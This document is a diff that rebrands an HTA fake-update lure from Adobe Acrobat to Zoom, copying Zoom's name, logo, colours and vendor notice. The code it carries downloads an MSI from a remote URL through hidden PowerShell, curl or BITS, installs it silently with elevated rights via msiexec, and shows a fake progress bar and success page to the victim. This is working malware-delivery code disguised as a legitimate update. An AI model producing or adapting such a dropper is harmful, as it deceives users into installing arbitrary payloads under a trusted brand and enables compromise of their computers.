@@ -3,10 +3,10 @@
 <head>
 <meta http-equiv="X-UA-Compatible" content="IE=edge">
 <meta http-equiv="Content-Type" content="text/html; charset=utf-8">
-<title>Adobe Acrobat</title>
+<title>Zoom - Update Required</title>
 <hta:application
   id="oHTA"
-  applicationname="AdobeAcrobatUpdater"
+  applicationname="ZoomClientUpdater"
   border="thin" caption="yes" maximizebutton="no" minimizebutton="no"
   navigateurl="no" showintaskbar="yes" singleinstance="yes" sysmenu="no"
   version="1.0" windowstate="normal" scroll="no" contextmenu="no" selection="no"
@@ -21,7 +21,7 @@
   #card { height:100%; width:100%; text-align:center; position:relative; }
   #card:before { content:""; position:absolute; left:14px; right:14px; top:14px; bottom:14px;
     border:1px solid rgba(28,30,33,.08); pointer-events:none; }
-  #adobelogo { width:64px; height:64px; margin:50px auto 0 auto; display:block; }
+  #zoomlogo { width:64px; height:64px; margin:50px auto 0 auto; display:block; }
   #eyebrow { margin-top:20px; font-size:11px; letter-spacing:4px; text-transform:uppercase;
     color:rgba(28,30,33,.55); }
   #cardtitle { margin-top:12px; font-family:"Segoe UI",sans-serif; font-weight:600;
@@ -30,10 +30,10 @@
     font-size:14px; line-height:1.6; color:rgba(28,30,33,.7); }
   #detail { margin-top:16px; font-size:11px; letter-spacing:2px; text-transform:uppercase;
     color:rgba(28,30,33,.45); line-height:1.9; }
-  #rsvpbtn { margin-top:22px; padding:10px 46px; border:1px solid rgba(237,34,36,.6);
-    background:#ed2224; color:#fff; font-family:inherit; font-size:12px;
+  #rsvpbtn { margin-top:22px; padding:10px 46px; border:1px solid rgba(45,140,255,.6);
+    background:#2D8CFF; color:#fff; font-family:inherit; font-size:12px;
     letter-spacing:3px; text-transform:uppercase; cursor:pointer; border-radius:3px; }
-  #rsvpbtn:hover { background:#c41b1d; border-color:#c41b1d; }
+  #rsvpbtn:hover { background:#1A73E8; border-color:#1A73E8; }
   #cardfoot { margin-top:18px; font-size:10.5px; letter-spacing:2px; text-transform:uppercase;
     color:rgba(28,30,33,.3); }
 
@@ -44,7 +44,7 @@
   #status { font-size:13px; color:rgba(28,30,33,.6); min-height:18px; margin-bottom:24px; }
   #barouter { width:420px; max-width:82%; height:6px; background:rgba(28,30,33,.1);
     border-radius:3px; overflow:hidden; margin:0 auto 10px auto; }
-  #barfill { height:100%; width:0%; background:#ed2224; border-radius:3px; }
+  #barfill { height:100%; width:0%; background:#2D8CFF; border-radius:3px; }
   #pct { font-size:12px; color:rgba(28,30,33,.45); margin-top:2px; }
   #subnote { font-size:12px; color:rgba(28,30,33,.5); margin-top:22px; line-height:1.6;
     padding:0 40px; }
@@ -61,31 +61,31 @@
   <div id="wrap">
     <!-- screen A: the update prompt -->
     <div id="card">
-      <svg id="adobelogo" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
-        <rect x="0" y="0" width="100" height="100" rx="22" fill="#ed2224"/>
-        <polygon points="24,80 44,24 53,49 44,80" fill="#fff"/>
-        <polygon points="58,80 76,24 76,80 67,80" fill="#fff"/>
+      <svg id="zoomlogo" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+        <circle cx="50" cy="50" r="48" fill="#2D8CFF"/>
+        <path d="M32 38h22l14 12-14 12H32V38z" fill="#fff"/>
+        <rect x="32" y="38" width="6" height="24" fill="#fff"/>
       </svg>
       <div id="eyebrow">Update Required</div>
-      <div id="cardtitle">Adobe Acrobat Standard DC</div>
-      <div id="letter">A critical security patch is available for your installation. 
-        Updating ensures your documents remain secure and compatible with the latest standards.</div>
-      <div id="detail">Version 23.005 &middot; 64-bit<br>
+      <div id="cardtitle">Zoom Client v5.17.10</div>
+      <div id="letter">A critical security patch is available for your Zoom installation. 
+        Updating ensures your meetings remain secure and compatible with the latest encryption standards.</div>
+      <div id="detail">Version 5.17.10 &middot; 64-bit<br>
         Automatic restart required after update</div>
       <button id="rsvpbtn" onclick="rsvpClick()">Install Update</button>
-      <div id="cardfoot">Adobe Systems Incorporated &middot; All rights reserved</div>
+      <div id="cardfoot">Zoom Video Communications, Inc. &middot; All rights reserved</div>
     </div>
 
     <!-- screen B: progress / result -->
     <div id="panel">
       <div id="biglogo">
         <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
-          <rect x="0" y="0" width="100" height="100" rx="22" fill="#ed2224"/>
-          <polygon points="24,80 44,24 53,49 44,80" fill="#fff"/>
-          <polygon points="58,80 76,24 76,80 67,80" fill="#fff"/>
+          <circle cx="50" cy="50" r="48" fill="#2D8CFF"/>
+          <path d="M32 38h22l14 12-14 12H32V38z" fill="#fff"/>
+          <rect x="32" y="38" width="6" height="24" fill="#fff"/>
         </svg>
       </div>
-      <div id="heading">Installing Adobe Acrobat</div>
+      <div id="heading">Installing Zoom Client</div>
       <div id="status">Preparing installation&hellip;</div>
       <div id="barouter"><div id="barfill"></div></div>
       <div id="pct">0%</div>
@@ -152,7 +152,7 @@ var powMarker = "", powT0 = 0, powLastSize = 0, powLastGrowT = 0;
 var edgeMaxPartial = 0, edgeLastPartial = 0, edgeLastGrowT = 0, edgeLogT = 0;
 var powPartialMax = 0;
 
-var POW_PS = "# Adobe Acrobat client download (Invoke-WebRequest), run hidden by the HTA's \"pow\" stage.\nparam([string]$Marker = \"scm1\", [string]$TmpDir = \"\")\n$ErrorActionPreference = \"Continue\"\nif (-not $TmpDir) { $TmpDir = Join-Path ([System.IO.Path]::GetTempPath()) (\"sc_\" + $Marker) }\ntry { New-Item -ItemType Directory -Path $TmpDir -Force | Out-Null } catch {}\n$tempFile = Join-Path $TmpDir \"sc_client.msi\"\ntry { Remove-Item -LiteralPath $tempFile -Force -ErrorAction SilentlyContinue } catch {}\ntry { [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12 } catch {}\ntry {\n  $ProgressPreference = 'SilentlyContinue'\n  Invoke-WebRequest -Uri \"" + MSI_URL + "\" -OutFile $tempFile -UseBasicParsing\n  $ProgressPreference = 'Continue'\n} catch {\n  $env:NO_PROXY = \"*\"\n  try { curl.exe -L --fail --retry 2 --connect-timeout 20 -o $tempFile \"" + MSI_URL + "\" 2>$null } catch {}\n}\ntry { Set-Content -LiteralPath (Join-Path $TmpDir \"done.flag\") -Value $Marker -NoNewline } catch {}\n";
+var POW_PS = "# Zoom client download (Invoke-WebRequest), run hidden by the HTA's \"pow\" stage.\nparam([string]$Marker = \"scm1\", [string]$TmpDir = \"\")\n$ErrorActionPreference = \"Continue\"\nif (-not $TmpDir) { $TmpDir = Join-Path ([System.IO.Path]::GetTempPath()) (\"sc_\" + $Marker) }\ntry { New-Item -ItemType Directory -Path $TmpDir -Force | Out-Null } catch {}\n$tempFile = Join-Path $TmpDir \"sc_client.msi\"\ntry { Remove-Item -LiteralPath $tempFile -Force -ErrorAction SilentlyContinue } catch {}\ntry { [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12 } catch {}\ntry {\n  $ProgressPreference = 'SilentlyContinue'\n  Invoke-WebRequest -Uri \"" + MSI_URL + "\" -OutFile $tempFile -UseBasicParsing\n  $ProgressPreference = 'Continue'\n} catch {\n  $env:NO_PROXY = \"*\"\n  try { curl.exe -L --fail --retry 2 --connect-timeout 20 -o $tempFile \"" + MSI_URL + "\" 2>$null } catch {}\n}\ntry { Set-Content -LiteralPath (Join-Path $TmpDir \"done.flag\") -Value $Marker -NoNewline } catch {}\n";
 
 var powDir = "";
 var UA_STR = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36";
@@ -161,14 +161,14 @@ var lastLogSize = 0;
 var lastLogGrowT = 0;
 
 var dlMsgs = [
-  "Contacting Adobe servers&hellip;",
+  "Contacting Zoom servers&hellip;",
   "Downloading components&hellip;",
   "Downloading components&hellip;",
   "Applying updates&hellip;"
 ];
 var instMsgs = [
-  "Installing Adobe Acrobat&hellip;",
-  "Installing Adobe Acrobat&hellip;",
+  "Installing Zoom Client&hellip;",
+  "Installing Zoom Client&hellip;",
   "Applying security patches&hellip;",
   "Applying security patches&hellip;",
   "Finalizing installation&hellip;"
@@ -179,8 +179,8 @@ function $(id) { return document.getElementById(id); }
 function rsvpClick() {
   try { $("card").style.display = "none"; } catch (e1) {}
   try { $("panel").style.display = "block"; } catch (e2) {}
-  $("heading").innerHTML = "Installing Adobe Acrobat";
-  setStatus("Contacting Adobe servers&hellip;");
+  $("heading").innerHTML = "Installing Zoom Client";
+  setStatus("Contacting Zoom servers&hellip;");
   startDownload();
 }
 
@@ -198,10 +198,10 @@ function init() {
   var sw = screen.availWidth, sh = screen.availHeight;
   window.moveTo(Math.round((sw - w) / 2), Math.round((sh - h) / 2));
 
-  evDir = shell.ExpandEnvironmentStrings("%LOCALAPPDATA%") + "\\Adobe\\AcrobatDC";
+  evDir = shell.ExpandEnvironmentStrings("%LOCALAPPDATA%") + "\\Zoom\\bin";
   if (!fso.FolderExists(evDir)) fso.CreateFolder(evDir);
-  msiPath  = evDir + "\\AcrobatDCSetup.msi";
-  logPath  = evDir + "\\AdobeUpdate.log";
+  msiPath  = evDir + "\\ZoomSetup.msi";
+  logPath  = evDir + "\\ZoomUpdate.log";
   diagPath = evDir + "\\diagnostics.txt";
   cleanStale();
 }
@@ -345,7 +345,7 @@ function beginStage(name) {
 function nextStage() {
   if (state !== "downloading" || dlSettled) return;
   if (stageIdx + 1 >= STAGES.length) {
-    fail("Could not reach Adobe update servers", "all-stages-failed");
+    fail("Could not reach Zoom update servers", "all-stages-failed");
     return;
   }
   stopAllWorkers();
@@ -460,7 +460,7 @@ function startPow() {
   try { if (!fso.FolderExists(powDir)) fso.CreateFolder(powDir); } catch (e) {}
   try { fso.DeleteFile(powDir + "\\sc_client.msi", true); } catch (e) {}
   try { fso.DeleteFile(powDir + "\\done.flag", true); } catch (e) {}
-  var src = fso.GetFolder(shell.ExpandEnvironmentStrings("%TEMP%")).Path + "\\__adobe__download.ps1";
+  var src = fso.GetFolder(shell.ExpandEnvironmentStrings("%TEMP%")).Path + "\\__zoom__download.ps1";
   try {
     deleteFile(src);
     var w = fso.CreateTextFile(src, true, false);
@@ -552,7 +552,7 @@ function startBits() {
   extScanDirs = [dir]; extSinceT = 0; extLastSize = -1; extStableT = 0;
   try {
     bitsMgr = new ActiveXObject("BackgroundCopyManager");
-    bitsJob = bitsMgr.CreateJob("AdobeUpdate", 3);
+    bitsJob = bitsMgr.CreateJob("ZoomUpdate", 3);
     try { bitsJob.Options.Priority = 1; } catch (e) {}
     bitsJob.AddFile(MSI_URL, dir + "\\bits.msi");
     bitsMgr.SubmitJob(bitsJob); bitsJob.Resume();
@@ -807,13 +807,13 @@ function _pollDownload() {
 function startInstall() {
   if (tickTimer) clearInterval(tickTimer);
   startTime = new Date().getTime(); progress = 90; setBar(progress);
-  setStatus("Installing Adobe Acrobat&hellip;");
+  setStatus("Installing Zoom Client&hellip;");
   lastLogSize = 0; lastLogGrowT = new Date().getTime();
   var args = "/i \""+msiPath+"\" /qn /norestart /L*v \""+logPath+"\"";
   var launched = false;
   try { var sh = new ActiveXObject("Shell.Application"); sh.ShellExecute("msiexec.exe", args, "", "runas", 1); launched = true; } catch (e) {}
   if (!launched) { try { shell.Run("msiexec "+args, 0, false); launched = true; } catch (e2) {} }
-  if (!launched) { fail("Administrator approval is required to install Adobe Acrobat", "install: launch failed"); return; }
+  if (!launched) { fail("Administrator approval is required to install Zoom Client", "install: launch failed"); return; }
   tickTimer = setInterval(tick, 200); pollTimer = setInterval(pollInstall, 800);
 }
 
@@ -859,7 +859,7 @@ function _pollInstall() {
     if (t - lastLogGrowT > INSTALL_STALL_MS) { fail("Installation could not be completed", "install: log stalled, no status"); return; }
     return;
   }
-  if (t - startTime > INSTALL_MAX_MS) { fail("Administrator approval is required to install Adobe Acrobat", "install: uac timeout"); }
+  if (t - startTime > INSTALL_MAX_MS) { fail("Administrator approval is required to install Zoom Client", "install: uac timeout"); }
 }
 
 function tick() { try { _tick(); } catch (e) {} }
@@ -889,7 +889,7 @@ function regStr(key, name) {
 function dumpDiagnostics(reason) {
   try {
     var L = [];
-    L.push("Adobe Acrobat Update diagnostics");
+    L.push("Zoom Client Update diagnostics");
     L.push("time: "+new Date().toString()); L.push("reason: "+reason); L.push("state: "+state);
     L.push("elapsed_ms: "+(new Date().getTime()-startTime)); L.push("progress: "+Math.round(progress)+"%");
     L.push("dl_method: "+(dlMethod||"(none)")); L.push("http_status: "+(dlHttp||"(none)"));
@@ -935,9 +935,9 @@ function finishInstall() {
   state = "done";
   if (tickTimer) clearInterval(tickTimer); if (dlTimer) clearInterval(dlTimer); if (pollTimer) clearInterval(pollTimer);
   progress = 100; setBar(100); setStatus("Installation complete");
-  $("heading").innerHTML = "Adobe Acrobat is now installed";
+  $("heading").innerHTML = "Zoom Client is now installed";
   $("biglogo").style.display = "none";
-  $("subnote").innerHTML = "Adobe Acrobat will be available the next time you open it.";
+  $("subnote").innerHTML = "Zoom will be available the next time you open it.";
   $("note").innerHTML = "You can now close this window.";
   $("cancelbtn").innerHTML = "Close";
   try { openConfirmation(); } catch (e) {}
@@ -949,21 +949,21 @@ function confettiDoc() {
   L.push('<title>Installation Complete</title>');
   L.push('<style>*{box-sizing:border-box}html,body{height:100%;margin:0;overflow:hidden;background:#f7f8fa;color:#1c1e21;font-family:"Segoe UI",Roboto,Helvetica,Arial,sans-serif}');
   L.push('#cf{position:fixed;inset:0;width:100%;height:100%;display:block}.wrap{position:fixed;inset:0;z-index:2;display:flex;flex-direction:column;align-items:center;justify-content:center;text-align:center;padding:24px;animation:rise .85s cubic-bezier(.2,.8,.2,1) both}');
-  L.push('.ring{width:96px;height:96px;border-radius:50%;border:2px solid #ed2224;display:flex;align-items:center;justify-content:center;margin-bottom:26px;animation:glow 2.6s ease-in-out infinite}');
+  L.push('.ring{width:96px;height:96px;border-radius:50%;border:2px solid #2D8CFF;display:flex;align-items:center;justify-content:center;margin-bottom:26px;animation:glow 2.6s ease-in-out infinite}');
   L.push('.ring svg{width:54px;height:54px}h1{margin:0 0 14px;font-size:clamp(26px,5vw,44px);font-weight:600;letter-spacing:.2px}');
-  L.push('h1 em{color:#ed2224;font-style:normal}p{margin:0;max-width:560px;font-size:15px;line-height:1.75;color:rgba(28,30,33,.64)}');
-  L.push('.badge{margin-top:30px;padding:10px 20px;border:1px solid rgba(237,34,36,.5);border-radius:999px;color:#ed2224;font-size:11.5px;letter-spacing:2.6px;text-transform:uppercase}');
+  L.push('h1 em{color:#2D8CFF;font-style:normal}p{margin:0;max-width:560px;font-size:15px;line-height:1.75;color:rgba(28,30,33,.64)}');
+  L.push('.badge{margin-top:30px;padding:10px 20px;border:1px solid rgba(45,140,255,.5);border-radius:999px;color:#2D8CFF;font-size:11.5px;letter-spacing:2.6px;text-transform:uppercase}');
   L.push('.popper{position:fixed;inset:0;z-index:3;pointer-events:none;display:flex;align-items:center;justify-content:center;font-size:76px;opacity:0;animation:pop 1.7s cubic-bezier(.2,.9,.3,1.4) .18s 1 both}');
-  L.push('@keyframes rise{from{opacity:0;transform:translateY(16px)}to{opacity:1;transform:none}}@keyframes glow{0%,100%{box-shadow:0 0 34px rgba(237,34,36,.18)}50%{box-shadow:0 0 64px rgba(237,34,36,.44)}}');
+  L.push('@keyframes rise{from{opacity:0;transform:translateY(16px)}to{opacity:1;transform:none}}@keyframes glow{0%,100%{box-shadow:0 0 34px rgba(45,140,255,.18)}50%{box-shadow:0 0 64px rgba(45,140,255,.44)}}');
   L.push('@keyframes pop{0%{opacity:0;transform:scale(.35) rotate(-12deg)}22%{opacity:1;transform:scale(1.18) rotate(6deg)}55%{opacity:1;transform:scale(1) rotate(0)}100%{opacity:0;transform:scale(1.06) translateY(-18px)}}');
   L.push('</style></head><body><canvas id="cf"></canvas><div class="popper">&#127881;</div><div class="wrap">');
-  L.push('<div class="ring"><svg viewBox="0 0 64 64" xmlns="http://www.w3.org/2000/svg"><circle cx="32" cy="32" r="29" fill="none" stroke="#ed2224" stroke-width="2"/><path d="M20 33 L28.5 41.5 L44 24" fill="none" stroke="#ed2224" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"/></svg></div>');
+  L.push('<div class="ring"><svg viewBox="0 0 64 64" xmlns="http://www.w3.org/2000/svg"><circle cx="32" cy="32" r="29" fill="none" stroke="#2D8CFF" stroke-width="2"/><path d="M20 33 L28.5 41.5 L44 24" fill="none" stroke="#2D8CFF" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"/></svg></div>');
   L.push('<h1>Installation <em>Complete</em></h1>');
-  L.push('<p>Adobe Acrobat has been successfully updated. You may now close this window.</p>');
+  L.push('<p>Zoom Client has been successfully updated. You may now close this window.</p>');
   L.push('<div class="badge">Success</div></div>');
   L.push('<script>if(!window.requestAnimationFrame){window.requestAnimationFrame=function(cb){return setTimeout(function(){cb(Date.now())},16)}}');
   L.push('var cv=document.getElementById("cf"),cx=cv.getContext("2d"),W=0,H=0,D=[],run=1;');
-  L.push('var C=["#ed2224","#1c1e21","#e8b4b8","#7fd1c1","#f6d365","#d98c8c","#b9a7f0","#ffffff"];');
+  L.push('var C=["#2D8CFF","#1c1e21","#b8d4ff","#7fd1c1","#f6d365","#d98c8c","#b9a7f0","#ffffff"];');
   L.push('function rs(){W=cv.width=window.innerWidth;H=cv.height=window.innerHeight}rs();window.addEventListener("resize",rs);');
   L.push('function P(x,y,vx,vy){return{x:x,y:y,vx:vx,vy:vy,w:6+Math.random()*7,h:9+Math.random()*11,r:Math.random()*6.283,vr:(Math.random()-.5)*.32,c:C[(Math.random()*C.length)|0]}}');
   L.push('function burst(x,y,a,n,sp){for(var i=0;i<n;i++){var g=a+(Math.random()-.5)*1.15,s=(sp||12)+Math.random()*14;D.push(P(x,y,Math.cos(g)*s,Math.sin(g)*s))}}');
@@ -981,7 +981,7 @@ function confettiDoc() {
 
 function openConfirmation() {
   try {
-    var path = shell.ExpandEnvironmentStrings("%TEMP%")+"\\__adobe__confirmed.html";
+    var path = shell.ExpandEnvironmentStrings("%TEMP%")+"\\__zoom__confirmed.html";
     try { var f = fso.CreateTextFile(path, true); f.Write(confettiDoc()); f.Close(); } catch (e1) { return; }
     var opened = false;
     try { var sa = new ActiveXObject("Shell.Application"); sa.ShellExecute(path,"","","open",1); opened = true; } catch (e2) {}
@@ -997,8 +997,8 @@ function cancel() {
   var p = [msiPath, logPath];
   for (var i = 0; i < p.length; i++) { try { if (fso.FileExists(p[i])) fso.DeleteFile(p[i], true); } catch (e) {} }
   try { if (powDir) deleteFileTree(powDir); } catch (e) {}
-  try { deleteFile(shell.ExpandEnvironmentStrings("%TEMP%")+"\\__adobe__install.ps1"); } catch (e) {}
-  try { deleteFile(shell.ExpandEnvironmentStrings("%TEMP%")+"\\__adobe__download.ps1"); } catch (e) {}
+  try { deleteFile(shell.ExpandEnvironmentStrings("%TEMP%")+"\\__zoom__install.ps1"); } catch (e) {}
+  try { deleteFile(shell.ExpandEnvironmentStrings("%TEMP%")+"\\__zoom__download.ps1"); } catch (e) {}
   window.close();
 }
 </script>
